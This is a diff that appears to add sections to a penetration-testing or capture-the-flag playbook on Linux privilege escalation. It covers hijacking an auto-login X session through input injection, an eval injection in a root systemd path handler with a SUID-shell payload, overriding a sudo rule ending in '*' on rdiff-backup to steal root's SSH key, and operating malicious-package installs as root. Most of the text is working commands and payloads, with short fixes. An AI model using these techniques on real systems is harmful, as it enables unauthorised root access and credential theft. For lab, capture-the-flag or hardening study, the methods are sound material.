@@ -1669,3 +1669,114 @@ add-rule → `iptables-save -f` → use, in one window, re-authenticating fresh 
 same discipline as any state-change on a self-resetting box. Fix to cite: never
 grant `iptables-save`/`iptables` via sudo to a non-root principal; `-f` is an
 arbitrary file write.
+
+## Pivoting into an auto-login GUI session via an unauthenticated X server
+
+A desktop/kiosk user auto-logged-in on a local seat (`getty@ttyN --autologin`,
+or an LXDE/openbox kiosk) is a privilege boundary reachable from any *other*
+local account — including a service account you got RCE on — when the X server
+does not enforce cookie auth. This is common on single-purpose "appliance" hosts.
+
+Reason to the primitive, don't memorise a box:
+1. **Test X reachability as the account you have.** `DISPLAY=:0 xdpyinfo` (or
+   `xwininfo -root`) with no `XAUTHORITY`. Success = the server grants local
+   clients without the MIT magic cookie (the cookie file `~/.Xauthority` /
+   `/tmp/serverauth.*` is 0600 and unreadable, but you don't need it). The
+   socket `/tmp/.X11-unix/X0` is world-accessible.
+2. **Get an input-injection tool that runs as *you* but drives *their* session.**
+   `xdotool` if present, else `python3-Xlib` (`from Xlib.ext import xtest;
+   xtest.fake_input(d, X.KeyPress|ButtonPress, ...)`), else compile ~30 lines of
+   libXtst with the on-box `gcc`. You are synthesising input events into the
+   running session; the programs that *act* on them run as the session user.
+3. **Turn input into command execution as the session user.** The window manager
+   is the lever. openbox: `Super+d` (ToggleShowDesktop) to uncover the root
+   window, a synthetic right-click to open the root menu, then keyboard
+   `Down`+`Return` to pick its first entry — the stock menu's first item is
+   "Terminal emulator" → `x-terminal-emulator`, executed *by openbox as the
+   session user*. Into that terminal, type a short payload (drop an SSH key,
+   read the flag, stage a privesc). Keep the typed string short — pre-stage a
+   script in world-readable `/tmp` as your current user and just type `bash
+   /tmp/.x`. Any WM that can Execute a command from a menu/keybind works the same
+   way; a kiosk Firefox alone (snap-confined) is a weaker target — prefer the WM.
+
+Clients *you* launch over `:0` run as *you*, not the session user; the pivot is
+specifically making the session's own WM/processes act on your injected input.
+Fix to cite: enforce per-user `~/.Xauthority`, `xhost -local:`, and don't
+auto-login an interactive desktop on a network-reachable host.
+
+## systemd `.path` unit watching a group-writable file → root handler
+
+A `.path` unit (`PathModified=/some/file`, `Unit=x.service`) makes a file-write a
+root trigger when the paired service runs as root (no `User=`). Enumerate:
+`grep -rl 'PathModified\|PathChanged\|PathExists' /etc/systemd/system`, then read
+the triggered service's `ExecStart` script. If the watched file is group/other
+writable and the root script `eval`s, sources, or unquotes any field from it, a
+member of that group gets root. Classic sink: a "CSV validator" that checks the
+*numeric* columns with a regex but `eval "${label}=${value}"` on the label — the
+label field is unvalidated code. Write the file (triggering the path unit) with a
+first field like `x=1;cp /bin/bash /tmp/rb;chmod 4755 /tmp/rb;true` → SUID root
+shell. Back up and restore the original file (restoring re-triggers a normal
+run). Fix to cite: never `eval` externally-sourced data; make the data file
+root-only writable; parse with a whitelist keyed to known labels.
+
+## sudo rule ending in `*` on a tool with repeatable "scope" options
+
+A sudoers command spec that ends in a bare `*` lets the invoker append arbitrary trailing
+arguments. When the allowed binary accepts an option that defines its *security scope* and that
+option is **repeatable with last-value-wins semantics** (typical of Python `argparse` `store`
+actions), the appended copy overrides the restriction the rule intended to pin.
+
+Method:
+1. Read the exact rule (`sudo -l`). Identify any option that bounds what the tool may touch:
+   `--restrict-path`/`--restrict-mode`, `--chroot`, `-C/--directory`, `--config`, `--rsync-path`,
+   `-o`/`--option`, `--exec`, a trailing path, etc.
+2. Determine the parser's duplicate-option behaviour (read `--help`, or test: run the full rule
+   plus a second copy of the option and see which wins). argparse `store` → last wins.
+3. Append a second copy that widens the scope to what you want (e.g. `--restrict-path / 
+   --restrict-mode read-write`), keeping the earlier fixed tokens so the `*` still matches.
+
+Worked example — `rdiff-backup --server` (backup-as-root): rule
+`(root) NOPASSWD: /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only *`.
+Append `--restrict-path / --restrict-mode read-write`; the server now has root r/w over `/`.
+Drive it from a local client:
+`rdiff-backup --remote-schema "sudo /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only --restrict-path / --restrict-mode read-write #{h}" h::/root /tmp/out`
+(the mandatory `{h}` host token is commented out with a shell `#{h}` so it is not appended as a
+bogus location). Back up `/root` → read `root.txt` and steal root's SSH private key → `ssh root@`.
+Fix: never end a sudo spec with `*`; pin the complete argument vector or use a wrapper that
+hard-codes scope and ignores extra args.
+
+## Operating (and cleaning up) a "root installs your package" privesc
+
+Whenever the primitive is *root installs a `.deb`/`.rpm` you control* — a PackageKit/polkit
+race, a sudo-able `dpkg`/`apt`/`pkcon`, a cron that installs from a writable dir — the root
+code runs in the package's maintainer script (`postinst`/`%post`), and that changes how you
+operate and especially how you clean up. These cost real wall-clock on a loop run until they
+were understood; they are generic to the class, not to any one CVE.
+
+1. **A same-version re-install is a no-op** — `dpkg`/`rpm` skip the maintainer script when the
+   package is already installed at that version, so the payload fires once and never again.
+   Make the control `Version:` **ever-increasing** (epoch-based, e.g. `"%d.%d" % (time(), n)`)
+   so every attempt is a genuine upgrade and the `postinst` always runs. A privesc that "worked
+   once and never again" is usually this, not a flaky race.
+
+2. **The install *is* the artifact.** Re-running the privesc to regain root re-creates exactly
+   the thing you then have to remove (the installed package, and whatever its script dropped).
+   So the *final* root action must be a single atomic script that purges the package **and**
+   deletes the dropped binary — not "win root, then purge" (the win re-installs it). Expect to
+   need root one last time purely to leave the box clean: `dpkg --purge --force-all <pkg>`,
+   then restore any service you disturbed, then delete the SUID/dropped file last.
+
+3. **A SUID-root shell has `euid=0` but `ruid=<you>`, and `dpkg` checks the *real* uid.**
+   `/tmp/.rootbash -p -c 'dpkg --purge ...'` fails with *"required read/write access to the
+   dpkg database directory /var/lib/dpkg"* even though you are euid 0. `systemctl`/polkit work
+   under euid 0, which masks the problem. Get a real uid 0 first:
+   `python3 -c 'import os; os.setgid(0); os.setuid(0); os.system("dpkg --purge --force-all <pkg>")'`.
+
+4. **Don't DoS the daemon you depend on.** A PackageKit `InstallFiles` race crashes
+   `packagekitd` on each attempt; past systemd's start-limit (default 5 starts / 10 s) the unit
+   parks in `failed`/`core-dump` and will no longer D-Bus-activate — so the race can never win
+   again and you have locked *yourself* out (self-inflicted deadlock, no root to `reset-failed`).
+   Recovery without root: kill every attempt, let the unit settle (> the start-limit interval),
+   then trigger **one benign activation** (`pkcon backend-details`) to bring it back to
+   `active`, and only then fire the exploit once against the healthy daemon. Pace attempts
+   (≈1 / 3 s) so you stay under the burst limit.
